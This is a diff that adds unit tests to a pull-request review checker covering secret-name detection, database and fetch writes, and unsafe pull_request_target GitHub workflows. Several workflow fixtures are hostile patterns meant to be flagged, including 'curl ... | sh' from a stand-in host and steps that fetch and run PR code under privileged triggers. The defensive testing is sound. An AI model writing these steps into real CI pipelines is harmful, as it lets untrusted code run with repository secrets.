@@ -865,6 +865,151 @@ class SdqgReviewRound2Tests(Base):
         self.assertIn("and 1 more (the AI finds them with git grep)", text)
 
 
+
+class CodeRabbitBf6Tests(Base):
+    """CodeRabbit's review of 54be255 on PR 68."""
+
+    def test_every_secret_name_in_a_destructure_is_checked(self):
+        r = self.repo({"app/api/x/route.ts": "export {}\n"}).pr({"app/api/x/route.ts":
+            "const { SUPABASE_SERVICE_ROLE_KEY, NEXT_PUBLIC_SUPABASE_SERVICE_ROLE_KEY } = process.env;\n"})
+        _, _, res = r.run()
+        self.assertIn("FAIL", status_of(res, "D2.5"))
+        self.assertIn("REVIEW", status_of(res, "D2.5"))
+
+    def pm1(self, text):
+        r = self.repo({"app/x.tsx": "export {}\n"}).pr({"app/x.tsx": text})
+        return status_of(r.run()[2], "PM1")
+
+    def test_set_delete_beside_a_query_is_review(self):
+        st = self.pm1('const seen = new Set<string>();\nconst { data } = await supabase.from("items").select("*");\n'
+                      'seen.delete(id);\n')
+        self.assertNotIn("FAIL", st)
+        self.assertIn("REVIEW", st)
+
+    def test_set_declared_in_unchanged_code_is_review(self):
+        r = self.repo({"app/x.tsx": "const seen = new Map();\nexport {}\n"}).pr(
+            {"app/x.tsx": 'const seen = new Map();\nexport {}\nawait supabase.from("t").select("*");\nseen.delete(id);\n'})
+        st = status_of(r.run()[2], "PM1")
+        self.assertNotIn("FAIL", st)
+
+    def test_unknown_receiver_beside_a_query_still_fails(self):
+        for text in ['const { data } = await supabase.from("items").select("*");\nseen.delete(id);\n',
+                     'const q = supabase.from("t");\nawait q.delete().eq("id", id);\n',
+                     'const db = createClient(u, k);\nawait db.from(TABLE).delete();\n',
+                     'await supabase.from("t").select("*", { count: "exact" }).delete();\n']:
+            with self.subTest(text=text):
+                self.assertIn("FAIL", self.pm1(text))
+
+    def test_template_and_unclear_lines_do_not_hide_a_write(self):
+        for text in ['const m = `ok ${await supabase.from("t").delete().eq("id", id)}`;\n',
+                     'const m = `${navigator.sendBeacon("/api/x", b)}`;\n',
+                     'const pat = `src/**\n/*.tsx`\nawait supabase.from("t").delete().eq("id", id)\n',
+                     '<p>Match /* globs</p>\nawait supabase.from("t").delete().eq("id", id)\n',
+                     "s.match(/(')/) && await supabase.from('t').delete().eq('id', \"x'\")\n"]:
+            with self.subTest(text=text):
+                self.assertIn("FAIL", self.pm1(text))
+
+    def test_more_write_escapes_fail(self):
+        for text in ['<p>Use: "</p><button onClick={() => fetch(u, { method: "POST" })}>Save</button><p>"</p>\n',
+                     'const help = `\n/* globs\n`; fetch(u, { method: "POST" }); const end = "*/";\n',
+                     'let q = new Set();\nq = supabase.from("t");\nawait q.delete().eq("id", id);\n',
+                     'const seen = new Set();\nconst f = (seen) => seen.delete(1);\nsupabase.from("t").select("*");\n',
+                     'fetch(u, { "method": "POST" });\n',
+                     'await axios.post(u, body);\n',
+                     'import { db } from "@/lib/db";\nawait db.from(TABLE).insert(row);\n']:
+            with self.subTest(text=text):
+                self.assertIn("FAIL", self.pm1(text))
+
+    def test_block_comment_does_not_carry_across_a_gap(self):
+        r = self.repo({"app/x.tsx": "a\nkeep\nb\n"}).pr(
+            {"app/x.tsx": '/* note\nkeep\nfetch(u, { method: "POST" }); */\n'})
+        self.assertIn("FAIL", status_of(r.run()[2], "PM1"))
+
+    def test_database_chains_still_fail(self):
+        for text in ['await supabase.from("items").insert(row);\n',
+                     'await supabase\n  .from("defects")\n  .update({ a: 1 })\n  .eq("id", id);\n',
+                     'await supabase.from(`t_${env}`).delete().eq("id", id);\n',
+                     '<button onClick={() => supabase.from("t").insert(r)}>x</button>\n']:
+            with self.subTest(text=text):
+                self.assertIn("FAIL", self.pm1(text))
+
+    def test_method_in_a_block_comment_or_string_is_review(self):
+        for text in ['/*\n * The server example uses\n * fetch(u, { method: "POST" })\n */\n',
+                     "const doc = \"call it with method: 'POST'\";\n"]:
+            with self.subTest(text=text):
+                st = self.pm1(text)
+                self.assertNotIn("FAIL", st)
+                self.assertIn("REVIEW", st)
+
+    def test_apostrophe_in_jsx_text_does_not_hide_a_write(self):
+        st = self.pm1("<p>Don't go, it won't take long</p><button onClick={()=>fetch(u,{method:\"POST\"})}>x</button>\n")
+        self.assertIn("FAIL", st)
+
+    def test_code_after_a_closed_block_comment_still_counts(self):
+        self.assertIn("FAIL", self.pm1('/*\n note\n*/ fetch(u, { method: "POST" });\n'))
+
+    def wf(self, steps):
+        return ("on: pull_request_target\npermissions:\n  contents: read\njobs:\n  a:\n    runs-on: ubuntu-24.04\n"
+                "    steps:\n" + steps)
+
+    def test_base_checkout_with_pr_number_still_fails(self):
+        # Kept strict on purpose: no list of safe steps proves a run line never fetches the PR.
+        steps = ("      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.base.sha }}\n"
+                 "      - run: gh pr edit ${{ github.event.number }} --add-label x\n")
+        code, _, res = self.repo().pr({".github/workflows/x.yml": self.wf(steps)}).run()
+        self.assertIn("FAIL", status_of(res, "SEC10"))
+
+    def test_number_with_a_hand_fetch_or_other_ref_fails(self):
+        for steps in ["      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.ref }}x\n"
+                      "      - run: echo ${{ github.event.number }}\n",
+                      "      - env:\n          N: ${{ github.event.number }}\n        run: git fetch origin pull/$N/head && npm ci\n",
+                      "      - uses: actions/checkout@v4\n        with:\n          ref: ${{ env.PR_REF }}\n"
+                      "      - run: echo ${{ github.event.number }}\n"]:
+            with self.subTest(steps=steps):
+                code, _, res = self.repo().pr({".github/workflows/x.yml": self.wf(steps)}).run()
+                self.assertEqual(code, 1)
+                self.assertIn("FAIL", status_of(res, "SEC10"))
+
+    def test_other_ways_to_bring_in_pr_code_fail(self):
+        env = "      - env:\n          PR: ${{ github.event.pull_request.number }}\n"
+        co = "      - uses: actions/checkout@v4\n"
+        for steps in [co + env + "        run: git -C . fetch origin pull/$PR/head:pr && npm test\n",
+                      co + env + "        run: gh pr diff $PR | patch -p1 && npm test\n",
+                      co + "      - uses: ./.github/actions/pr-checkout\n        with:\n          number: ${{ github.event.number }}\n",
+                      co + "      - uses: someorg/checkout-pr@v1\n        with:\n          pr: ${{ github.event.number }}\n",
+                      co + env + "        run: curl -sL https://example.test/$PR | sh\n"]:
+            with self.subTest(steps=steps):
+                code, _, res = self.repo().pr({".github/workflows/x.yml": self.wf(steps)}).run()
+                self.assertEqual(code, 1)
+                self.assertIn("FAIL", status_of(res, "SEC10"))
+
+    def test_no_checkout_but_another_way_in_fails(self):
+        env = "      - env:\n          N: ${{ github.event.number }}\n"
+        for steps in [env + "        run: /usr/bin/gh pr diff $N | patch -p1 && npm test\n",
+                      env + "        run: wget2 https://example.test/$N\n"]:
+            with self.subTest(steps=steps):
+                code, _, res = self.repo().pr({".github/workflows/x.yml": self.wf(steps)}).run()
+                self.assertIn("FAIL", status_of(res, "SEC10"))
+        wf = ("on: pull_request_target\njobs:\n  a:\n    runs-on: ubuntu-24.04\n"
+              "    container: ghcr.io/o/r:pr-${{ github.event.number }}\n    steps:\n      - run: echo hi\n")
+        code, _, res = self.repo().pr({".github/workflows/x.yml": wf}).run()
+        self.assertIn("FAIL", status_of(res, "SEC10"))
+
+    def test_reusable_workflow_job_with_pr_number_fails(self):
+        wf = ("on: pull_request_target\njobs:\n  a:\n    uses: ./.github/workflows/build.yml\n"
+              "    with:\n      pr: ${{ github.event.number }}\n")
+        code, _, res = self.repo().pr({".github/workflows/x.yml": wf}).run()
+        self.assertIn("FAIL", status_of(res, "SEC10"))
+
+    def test_jobs_as_a_list_does_not_crash(self):
+        code, _, res = self.repo().pr({".github/workflows/x.yml": "on: push\njobs:\n  - a\n"}).run()
+        self.assertTrue(status_of(res, "SEC10"))
+
+    def test_rules_json_says_the_importer_list_is_capped(self):
+        rules = (HERE.parent / "rules.json").read_text(encoding="utf-8")
+        self.assertNotIn("lists every importer", rules)
+
+
 class PriorRunTests(unittest.TestCase):
     def runs(self, runs):
         from unittest import mock
